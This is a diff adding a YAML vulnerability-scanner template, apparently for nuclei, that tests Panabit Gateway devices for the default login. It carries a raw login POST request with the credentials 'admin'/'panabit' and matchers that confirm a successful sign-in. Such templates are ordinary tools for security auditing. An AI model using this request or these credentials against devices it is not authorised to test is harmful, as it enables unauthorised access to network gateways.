@@ -1,0 +1,74 @@
+id: panabit-default-login
+name: Panabit Gateway - Default Login
+author: pikpikcu,ritikchaddha
+severity: critical
+description: Panabit Gateway default credentials were discovered.
+tags:
+- panabit
+- default-login
+- intrusive
+- vuln
+- nuclei
+references:
+- https://max.book118.com/html/2017/0623/117514590.shtm
+- https://en.panabit.com/wp-content/uploads/Panabit-Intelligent-Application-Gateway-04072020.pdf
+- https://topic.alibabacloud.com/a/panabit-monitoring-installation-tutorial_8_8_20054193.html
+info:
+  cwe-id: CWE-1391
+  cvss-score: 9.8
+  cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /login/userverify.cgi HTTP/1.1
+
+    Host: {{Host}}
+
+    Origin: {{BaseURL}}
+
+    Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryAjZMsILtbrBp8VbC
+
+    Referer: {{BaseURL}}/login/login.htm
+
+    Accept-Encoding: gzip, deflate
+
+    Accept-Language: en-GB,en-US;q=0.9,en;q=0.8
+
+
+    ------WebKitFormBoundaryAjZMsILtbrBp8VbC
+
+    Content-Disposition: form-data; name="username"
+
+
+    {{username}}
+
+    ------WebKitFormBoundaryAjZMsILtbrBp8VbC
+
+    Content-Disposition: form-data; name="password"
+
+
+    {{password}}
+
+    ------WebKitFormBoundaryAjZMsILtbrBp8VbC--'
+  attack: pitchfork
+  payloads:
+    username:
+    - admin
+    password:
+    - panabit
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - <META HTTP-EQUIV=REFRESH CONTENT="0;URL=/index.htm">
+    - urn:schemas-microsoft-com:vml
+  - type: word
+    part: header
+    words:
+    - paonline_admin
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
